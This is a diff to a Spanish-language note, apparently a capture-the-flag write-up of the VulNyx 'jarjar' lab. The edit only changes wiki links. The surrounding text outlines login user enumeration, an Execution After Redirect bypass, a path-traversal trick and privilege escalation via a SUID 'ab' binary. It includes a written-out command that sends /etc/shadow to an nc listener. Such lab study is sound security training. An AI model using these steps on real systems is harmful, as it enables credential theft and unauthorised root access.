@@ -24,7 +24,7 @@ web → vhost `jarjar.nyx` → **user enumeration** por mensaje de error del log
 
 ## Foothold — EAR → LFI approved-path
 
-> **Técnica:** [[MOC - Broken access control]] · [[EAR - Execution After Redirect]] · [[Autenticación - enumeración de usuarios]] · [[MOC - File inclusion]] · [[Path traversal - matriz de referencia]]
+> **Técnica:** [[MOC - Broken access control]] · [[Autenticación - enumeración de usuarios]] · [[MOC - File inclusion]] · [[Path traversal - matriz de referencia]]
 >
 > 1. **User enum:** `JarJar` → "Invalid Password" (existe); `admin` → "Invalid Username or Password" (no existe).
 > 2. **EAR:** al pedir `admin.php`, el PHP hace `header("Location: login.php")` **sin `exit;`** → el cuerpo protegido viaja igual. Intercepto la respuesta y cambio `302`→`200` → veo el panel (y rutas tipo `secure_files_admin/`).
@@ -35,7 +35,7 @@ web → vhost `jarjar.nyx` → **user enumeration** por mensaje de error del log
 
 ## Root — SUID ab exfiltra /etc/shadow
 
-> **Técnica:** [[Enumeración de privesc Linux - matriz de referencia]] (SUID) · [[ab (Apache Benchmark) - lectura/exfiltración SUID (GTFOBins)]] · [[Cracking offline - matriz de referencia]]
+> **Técnica:** [[Enumeración de privesc Linux - matriz de referencia]] (SUID) · [[Cracking offline - matriz de referencia]]
 >
 > 1. No hay `sudo`; `find / -perm -4000` → `/usr/bin/ab` (SUID). Está en GTFOBins: `-p` POSTea un archivo a una URL.
 > 2. `nc -lvnp 4444` + `ab -p /etc/shadow http://<ip>:4444/shadow` → recibo `/etc/shadow`.
@@ -46,7 +46,7 @@ web → vhost `jarjar.nyx` → **user enumeration** por mensaje de error del log
 
 ## Qué me llevo
 
-- [ ] Técnicas que alimenta este box → [[EAR - Execution After Redirect]] · [[Path traversal - matriz de referencia]] · [[ab (Apache Benchmark) - lectura/exfiltración SUID (GTFOBins)]] (`probado:` → fecha real **solo si lo corrí**, `contexto: vulnyx-jarjar`)
+- [ ] Técnicas que alimenta este box → [[MOC - Broken access control]] · [[Path traversal - matriz de referencia]] · [[Enumeración de privesc Linux - matriz de referencia]] (`probado:` → fecha real **solo si lo corrí**, `contexto: vulnyx-jarjar`)
 - [ ] Candidato a zettel: **EAR (Execution After Redirect)** — contenido protegido en el body de un `302` porque falta `exit;` tras `header(Location)`. Interceptar y cambiar a `200`. Enlace naranja arriba.
 - [ ] Candidato a fila de matriz (`[[MOC - File inclusion]]`): **bypass de approved-path** (`./<path-requerido>/../../..`).
 
